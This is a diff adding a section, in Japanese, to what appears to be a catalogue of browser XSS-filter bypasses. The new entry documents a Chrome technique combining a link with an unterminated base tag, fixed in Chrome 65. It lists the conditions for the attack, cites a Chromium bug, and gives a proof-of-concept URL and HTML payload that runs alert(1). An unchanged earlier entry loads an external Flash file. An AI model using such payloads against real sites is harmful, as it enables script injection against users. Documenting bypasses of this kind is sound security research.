@@ -131,5 +131,24 @@ https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%
 ```html
 <object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
 ```
+## リンクと半端なbaseタグの利用(Chrome)
+補足:
+
+Chrome 65で修正。
+
+攻撃可能条件:
+1. 任意のタグが書けるXSSがある
+2. 直後に空白文字がある
+3. それ以降に`'"`がある
+
+参考URL:
+* https://bugs.chromium.org/p/chromium/issues/detail?id=719962
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?type=4&q=%3Ca%20href=/**/alert(1)%3EXSS%3C/a%3E%3Cbase%20href=%22javascript:\
+```html
+<div> <a href=/**/alert(1)>XSS</a><base href="javascript:\ </div><div id="x"></div>
+```
 # IE/EdgeのXSSフィルター
 WIP
